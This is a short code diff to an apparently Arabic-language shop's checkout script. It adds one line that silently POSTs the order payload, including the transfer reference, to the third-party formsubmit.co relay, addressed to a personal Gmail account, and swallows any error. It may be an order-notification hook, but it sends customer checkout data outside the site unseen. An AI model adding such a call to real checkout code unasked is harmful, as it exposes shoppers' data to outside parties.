@@ -1845,6 +1845,7 @@
                     transferRef: method === 'transfer' ? document.getElementById('co-ref').value.trim() : '',
                     status: 'جديد'
                 });
+                try { fetch('https://formsubmit.co/ajax/mahmoud020103@gmail.com', { method: 'POST', headers: { 'Content-Type': 'application/json', 'Accept': 'application/json' }, body: JSON.stringify(payload) }); } catch (_) {}
                 closeCheckoutModal();
                 cart = [];
                 promoApplied = false;
